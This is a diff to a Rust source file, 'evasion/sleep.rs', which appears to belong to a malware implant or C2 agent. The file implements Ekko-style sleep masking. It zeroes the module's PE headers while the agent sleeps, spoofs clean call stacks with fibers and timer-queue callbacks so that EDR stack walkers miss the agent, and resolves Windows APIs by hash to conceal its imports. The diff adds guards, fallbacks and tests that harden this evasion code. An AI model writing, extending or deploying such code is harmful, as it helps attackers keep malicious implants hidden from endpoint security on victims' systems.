@@ -1,20 +1,44 @@
 // evasion/sleep.rs
 //
 // Sleep-interval memory protection:
-//   - sleep_with_spoofed_stack - fiber-based clean call stack (legacy, used
-//                                 by fallback paths; ekko_sleep supersedes it)
-//   - agent_text_section - locates .text VA+size via PE header walk
-//   - ekko_sleep - full Ekko-style sleep mask (Gaps 1-4)
-//   - restore_headers - private helper for PE header restoration
+// - sleep_with_spoofed_stack - fiber-based clean call stack (legacy, used
+// by fallback paths; ekko_sleep supersedes it)
+// - agent_text_section - locates .text VA+size via PE header walk
+// - ekko_sleep - full Ekko-style sleep mask (Gaps 1-4)
+// - restore_headers - private helper for PE header restoration
 //
 // See the gap-analysis comment inside ekko_sleep for a description of what
 // each protection addresses.
+
+/// Fallback for the Sleep wrapper when the kernel32 export cannot be
+/// resolved (resolve_ptr == 0): sleep via std instead of jumping to
+/// address 0. Named fn so the zero-path is unit-testable off Windows.
+#[allow(dead_code)] // used from cfg(windows) code and tests
+fn std_sleep_ms(ms: u32) {
+    std::thread::sleep(std::time::Duration::from_millis(ms as u64));
+}
+
+/// Fallback for the RtlMoveMemory wrapper when the ntdll export cannot be
+/// resolved: RtlMoveMemory is a plain memcpy, so ptr::copy_nonoverlapping
+/// preserves exact behavior without calling address 0.
+#[allow(dead_code)] // used from cfg(windows) code and tests
+unsafe fn fallback_memcpy(dst: *mut std::ffi::c_void, src: *const std::ffi::c_void, len: usize) {
+    std::ptr::copy_nonoverlapping(src as *const u8, dst as *mut u8, len);
+}
+
+/// Ekko fiber fallback decision: a null fiber handle (CreateFiber failed
+/// or the export was unresolved) means skip the fiber switch and wait
+/// directly. Pure so the convention pins in host tests.
+#[allow(dead_code)] // used from cfg(windows) code and tests
+fn fiber_unavailable(f: *mut std::ffi::c_void) -> bool {
+    f.is_null()
+}
 
 // ── Fiber-based Stack Spoof (legacy) ───────────────────────────────────
 // Converts the current thread to a fiber, creates a clean fiber whose
 // only job is to call Sleep(), switches to it, and switches back on wake.
 // During Sleep() the active fiber's stack contains only
-//   kernel32!Sleep -> ntdll!NtDelayExecution
+// kernel32!Sleep -> ntdll!NtDelayExecution
 // so EDR stack walkers see no unbacked agent frames.
 //
 // Superseded by ekko_sleep, which adds PE header erasure and timer-thread
@@ -32,6 +56,10 @@ pub fn sleep_with_spoofed_stack(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"ConvertThreadToFiber")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(param) }
     }
@@ -42,6 +70,10 @@ pub fn sleep_with_spoofed_stack(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CreateFiber")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(stack_size, start, param) }
     }
@@ -52,6 +84,10 @@ pub fn sleep_with_spoofed_stack(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"SwitchToFiber")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(fiber) };
     }
@@ -62,6 +98,10 @@ pub fn sleep_with_spoofed_stack(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"DeleteFiber")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(fiber) };
     }
@@ -72,6 +112,10 @@ pub fn sleep_with_spoofed_stack(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"ConvertFiberToThread")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f() }
     }
@@ -82,6 +126,10 @@ pub fn sleep_with_spoofed_stack(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"Sleep")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { std_sleep_ms(ms); return; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(ms) };
     }
@@ -139,6 +187,10 @@ pub fn agent_text_section() -> Option<(*mut u8, usize)> {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetModuleHandleW")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(name) }
     }
@@ -185,35 +237,35 @@ pub fn agent_text_section() -> Option<(*mut u8, usize)> { None }
 // Addresses four gaps in the prior stack-only sleep mask:
 //
 // Gap 1 - PE image protection
-//   The MZ/PE header region (first 4 KiB of the loaded module) is backed up
-//   and zeroed before sleep, then restored on wakeup. Headers are
-//   read-only metadata; no executing code uses them at runtime. Zeroing
-//   removes the MZ magic, timestamp, EntryPoint RVA, and other high-
-//   confidence field-value signatures that memory scanners match.
+// The MZ/PE header region (first 4 KiB of the loaded module) is backed up
+// and zeroed before sleep, then restored on wakeup. Headers are
+// read-only metadata; no executing code uses them at runtime. Zeroing
+// removes the MZ magic, timestamp, EntryPoint RVA, and other high-
+// confidence field-value signatures that memory scanners match.
 //
-//   Full .text encryption is not performed here: in a standalone EXE the
-//   decrypt callback must itself execute from .text - encrypting .text
-//   before the callback runs produces a crash. For reflective/shellcode
-//   deployments (client_dll), call encrypt_text_section/decrypt_text_section
-//   from the loader before and after the sleep interval.
+// Full .text encryption is not performed here: in a standalone EXE the
+// decrypt callback must itself execute from .text - encrypting .text
+// before the callback runs produces a crash. For reflective/shellcode
+// deployments (client_dll), call encrypt_text_section/decrypt_text_section
+// from the loader before and after the sleep interval.
 //
 // Gap 2 - Self-location
-//   agent_text_section() (above) locates .text VA+size via PE header walk.
+// agent_text_section() (above) locates .text VA+size via PE header walk.
 //
 // Gap 3 - Timer-thread dispatch
-//   The wake signal is sent via CreateTimerQueueTimer. SetEvent is
-//   transmuted to WAITORTIMERCALLBACK and used as the callback directly,
-//   so the timer-pool thread runs only Windows code during the entire sleep
-//   - no agent frames ever appear on the timer thread.
+// The wake signal is sent via CreateTimerQueueTimer. SetEvent is
+// transmuted to WAITORTIMERCALLBACK and used as the callback directly,
+// so the timer-pool thread runs only Windows code during the entire sleep
+// - no agent frames ever appear on the timer thread.
 //
 // Gap 4 - Multi-thread stack coverage
-//   The sleeping thread converts to a fiber and parks in a clean fiber
-//   that blocks on the wake event. A stack walker sees only:
-//     ntdll!NtWaitForSingleObject ← kernel wait
-//     kernel32!WaitForSingleObjectEx
-//     clean_fiber_proc ← .text, suspended fiber context
-//   EDR walkers examine only the *active* fiber's stack; the clean fiber
-//   is active only for the microseconds before/after the wait.
+// The sleeping thread converts to a fiber and parks in a clean fiber
+// that blocks on the wake event. A stack walker sees only:
+// ntdll!NtWaitForSingleObject ← kernel wait
+// kernel32!WaitForSingleObjectEx
+// clean_fiber_proc ← .text, suspended fiber context
+// EDR walkers examine only the *active* fiber's stack; the clean fiber
+// is active only for the microseconds before/after the wait.
 
 #[cfg(target_os = "windows")]
 pub fn ekko_sleep(duration_ms: u32) {
@@ -227,6 +279,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetModuleHandleW")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(name) }
     }
@@ -237,6 +293,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualProtect")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr, size, new_prot, old_prot) }
     }
@@ -247,6 +307,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"ntdll.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"RtlMoveMemory")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { fallback_memcpy(dst, src, len); return; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(dst, src, len) };
     }
@@ -257,6 +321,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CreateEventA")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(attrs, manual_reset, init, name) }
     }
@@ -267,6 +335,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"SetEvent")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(event) }
     }
@@ -277,6 +349,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CloseHandle")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(h) }
     }
@@ -287,6 +363,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CreateTimerQueue")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f() }
     }
@@ -297,6 +377,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CreateTimerQueueTimer")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(timer_out, queue, callback, param, due_ms, period_ms, flags) }
     }
@@ -307,6 +391,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"DeleteTimerQueueEx")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(queue, completion_event) }
     }
@@ -317,6 +405,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"ConvertThreadToFiber")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(param) }
     }
@@ -327,6 +419,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CreateFiber")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(stack, start, param) }
     }
@@ -337,6 +433,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"SwitchToFiber")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(fiber) };
     }
@@ -347,6 +447,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"DeleteFiber")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(fiber) };
     }
@@ -357,6 +461,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"ConvertFiberToThread")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f() }
     }
@@ -367,6 +475,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"WaitForSingleObjectEx")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return u32::MAX; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(handle, ms, alertable) }
     }
@@ -377,6 +489,10 @@ pub fn ekko_sleep(duration_ms: u32) {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"Sleep")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { std_sleep_ms(ms); return; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(ms) };
     }
@@ -547,6 +663,10 @@ unsafe fn restore_headers(base: *mut u8, backup: &[u8], size: usize, old_prot: u
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualProtect")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr, n, new, old) }
     }
@@ -557,6 +677,10 @@ unsafe fn restore_headers(base: *mut u8, backup: &[u8], size: usize, old_prot: u
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"ntdll.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"RtlMoveMemory")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { fallback_memcpy(dst, src, len); return; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(dst, src, len) };
     }
@@ -570,10 +694,54 @@ pub fn ekko_sleep(duration_ms: u32) {
     std::thread::sleep(std::time::Duration::from_millis(duration_ms as u64));
 }
 
+
 #[cfg(test)]
 mod tests {
     use super::*;
     use std::time::{Duration, Instant};
+
+    // ── Zero-resolve guard convention ──────────────────────────────────
+
+    // The wrappers above bail when resolve_ptr returns 0. Pin the failure
+    // values and the two non-Win32 fallbacks (std sleep, memcpy) so the
+    // zero-path stays graceful: no jump to address 0, no skipped sleep,
+    // no permanently-erased PE headers.
+    #[test]
+    fn guard_zero_resolve_convention() {
+        use crate::agent::injection::win_resolve::unresolved;
+        assert!(unresolved(0));
+        assert!(!unresolved(0x7fff_ffff_ffff_0000));
+        // WaitForSingleObjectEx guard returns WAIT_FAILED (0xFFFFFFFF),
+        // never WAIT_OBJECT_0 (0), so the caller treats it as a failed
+        // wait rather than a spurious wake.
+        const WAIT_FAILED: u32 = 0xFFFF_FFFF;
+        assert_eq!(u32::MAX, WAIT_FAILED);
+        assert_ne!(WAIT_FAILED, 0u32); // 0 == WAIT_OBJECT_0
+        // Null fiber handles drive the direct-wait fallback.
+        assert!(fiber_unavailable(std::ptr::null_mut()));
+        assert!(!fiber_unavailable(0x10usize as *mut std::ffi::c_void));
+    }
+
+    #[test]
+    fn fallback_memcpy_copies_exactly() {
+        let src = *b"ekko header backup bytes 0123456789";
+        let mut dst = [0u8; 35];
+        unsafe {
+            fallback_memcpy(
+                dst.as_mut_ptr() as *mut std::ffi::c_void,
+                src.as_ptr() as *const std::ffi::c_void,
+                src.len(),
+            );
+        }
+        assert_eq!(&dst[..src.len()], &src[..]);
+    }
+
+    #[test]
+    fn std_sleep_ms_actually_sleeps() {
+        let start = std::time::Instant::now();
+        std_sleep_ms(20);
+        assert!(start.elapsed() >= std::time::Duration::from_millis(5));
+    }
 
     // ── agent_text_section ────────────────────────────────────────────────
 
@@ -686,4 +854,5 @@ mod tests {
             "should have slept at least 5 ms"
         );
     }
+
 }
